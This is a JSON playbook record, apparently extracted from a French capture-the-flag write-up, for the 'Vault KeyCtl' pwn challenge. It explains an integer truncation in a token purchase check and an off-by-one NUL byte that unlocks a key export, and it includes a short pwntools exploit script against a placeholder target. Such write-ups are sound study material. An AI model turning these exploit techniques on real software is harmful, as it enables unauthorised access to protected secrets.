@@ -1,0 +1,223 @@
+{
+  "id": "dazbot13-boopt-hackerlab-benin-2026-wu-ab846c9e26c5",
+  "technique_id": "TECH-731AD22253253D2B",
+  "name": "Vault KeyCtl : Pwn · Integer truncation + OOB null byte",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "buffer_overflow",
+  "platform": "Hackerlab Benin 2026 Wu",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Le CLI HSM vault-keyctl a deux vulnérabilités chaînées : un overflow entier sur l'achat de tokens (coût vérifié sur 16 bits seulement) et un null byte OOB lors de la saisie du PIN (NUL terminal écrit hors du buffer PIN, écrase un flag de verrouillage sur la stack). Les deux combinés donnent accès à l'export de la master key.",
+  "concept": "Le CLI HSM vault-keyctl a deux vulnérabilités chaînées : un overflow entier sur l'achat de tokens (coût vérifié sur 16 bits seulement) et un null byte OOB lors de la saisie du PIN (NUL terminal écrit hors du buffer PIN, écrase un flag de verrouillage sur la stack). Les deux combinés donnent accès à l'export de la master key.",
+  "objective": "Reproduce the documented solution for Vault KeyCtl : Pwn · Integer truncation + OOB null byte and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Vulnérabilité 1 : integer truncation sur Token Market",
+    "Vulnérabilité 2 : null byte OOB sur le PIN",
+    "Exploitation complète",
+    "Exploitation complète (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "HLB2026{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "DazBot13-boopt/hackerlab-benin-2026-wu",
+    "url": "https://github.com/DazBot13-boopt/hackerlab-benin-2026-wu/blob/facce28709e521f4750037cadaaef9d6356eb723/pwn/vault-keyctl.md",
+    "author": "DazBot13-boopt",
+    "license": "not stated",
+    "path": "pwn/vault-keyctl.md",
+    "commit": "facce28709e521f4750037cadaaef9d6356eb723",
+    "retrieved_at": "2026-11-27T13:03:47.806661+00:00",
+    "content_sha256": "562471881fd6650fa4e9b2747c809afc2ca46d0459986c76e0f90c86b85dd0ff",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "468372a47e8ad83110b0478c2375a5dbc7cea96454b8effa1000f4ba39109027",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/DazBot13-boopt/hackerlab-benin-2026-wu/blob/facce28709e521f4750037cadaaef9d6356eb723/pwn/vault-keyctl.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/DazBot13-boopt/hackerlab-benin-2026-wu/blob/facce28709e521f4750037cadaaef9d6356eb723/pwn/vault-keyctl.md"
+  ],
+  "source_repository": "DazBot13-boopt/hackerlab-benin-2026-wu",
+  "author": "DazBot13-boopt",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T13:03:47.806809+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Vault KeyCtl : Pwn · Integer truncation + OOB null byte",
+      "general",
+      "Hackerlab Benin 2026 Wu"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "vuln-rabilit-1-integer-truncation-sur-token-market",
+      "phase": "analysis",
+      "title": "Vulnérabilité 1 : integer truncation sur Token Market",
+      "action": "La commande buy calcule le coût qty * 50 en 32 bits, mais la comparaison avec le solde (cmp dx, credits) n'utilise que les 16 bits de poids faible (dx). Un dépassement fait repasser le coût apparent à zéro. Avec qty=1311 : 1311 * 50 = 65550. En 16 bits : 65550 & 0xffff = 14. Le solde initial est 1000 crédits, donc 14 ≤ 1000 passe. On obtient 1311 tokens, ce qui dépasse le seuil de 500 tokens requis pour le niveau ELEVATED.\n\nDocumented artifact:\nbuy qty=1311",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnérabilité 2 : null byte OOB sur le PIN",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vuln-rabilit-2-null-byte-oob-sur-le-pin",
+      "phase": "analysis",
+      "title": "Vulnérabilité 2 : null byte OOB sur le PIN",
+      "action": "La commande export demande un PIN. movb 0, pin[len] place le terminateur NUL à pin[maxlen] (position 16 sur un buffer de 16 bytes). Ce NUL écrase un octet de lock_flag adjacent sur la stack à rsp+0x30. La vérification FNV-1a du PIN est calculée mais jamais comparée au résultat attendu. Il suffit de fournir un PIN de 16 caractères quelconques pour déclencher l'écriture du NUL et déverrouiller l'export.",
+      "purpose": "",
+      "precondition": "",
+      "command": "export PIN=AAAAAAAAAAAAAAAA",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation complète",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-compl-te",
+      "phase": "exploitation",
+      "title": "Exploitation complète",
+      "action": "La master key est affichée via getenv(\"FLAG\") après déverrouillage :",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nio = remote(\"{target_ip}\", 9000)\nio.sendlineafter(b\"> \", b\"buy qty=1311\")\nio.sendlineafter(b\"> \", b\"export\")\nio.sendlineafter(b\"PIN: \", b\"A\" * 16)\nio.recvuntil(b\"FLAG\")\nprint(io.recvline())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-compl-te-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation complète (command 2)",
+      "action": "La master key est affichée via getenv(\"FLAG\") après déverrouillage :\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "vuln-rabilit-1-integer-truncation-sur-token-market",
+      "phase": "analysis",
+      "title": "Vulnérabilité 1 : integer truncation sur Token Market",
+      "action": "La commande buy calcule le coût qty * 50 en 32 bits, mais la comparaison avec le solde (cmp dx, credits) n'utilise que les 16 bits de poids faible (dx). Un dépassement fait repasser le coût apparent à zéro. Avec qty=1311 : 1311 * 50 = 65550. En 16 bits : 65550 & 0xffff = 14. Le solde initial est 1000 crédits, donc 14 ≤ 1000 passe. On obtient 1311 tokens, ce qui dépasse le seuil de 500 tokens requis pour le niveau ELEVATED.\n\nDocumented artifact:\nbuy qty=1311",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnérabilité 2 : null byte OOB sur le PIN",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vuln-rabilit-2-null-byte-oob-sur-le-pin",
+      "phase": "analysis",
+      "title": "Vulnérabilité 2 : null byte OOB sur le PIN",
+      "action": "La commande export demande un PIN. movb 0, pin[len] place le terminateur NUL à pin[maxlen] (position 16 sur un buffer de 16 bytes). Ce NUL écrase un octet de lock_flag adjacent sur la stack à rsp+0x30. La vérification FNV-1a du PIN est calculée mais jamais comparée au résultat attendu. Il suffit de fournir un PIN de 16 caractères quelconques pour déclencher l'écriture du NUL et déverrouiller l'export.",
+      "purpose": "",
+      "precondition": "",
+      "command": "export PIN=AAAAAAAAAAAAAAAA",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation complète",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-compl-te",
+      "phase": "exploitation",
+      "title": "Exploitation complète",
+      "action": "La master key est affichée via getenv(\"FLAG\") après déverrouillage :",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nio = remote(\"{target_ip}\", 9000)\nio.sendlineafter(b\"> \", b\"buy qty=1311\")\nio.sendlineafter(b\"> \", b\"export\")\nio.sendlineafter(b\"PIN: \", b\"A\" * 16)\nio.recvuntil(b\"FLAG\")\nprint(io.recvline())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-compl-te-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation complète (command 2)",
+      "action": "La master key est affichée via getenv(\"FLAG\") après déverrouillage :\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T13:03:49.395186+00:00",
+  "updated_at": "2026-11-29T12:14:24+00:00"
+}
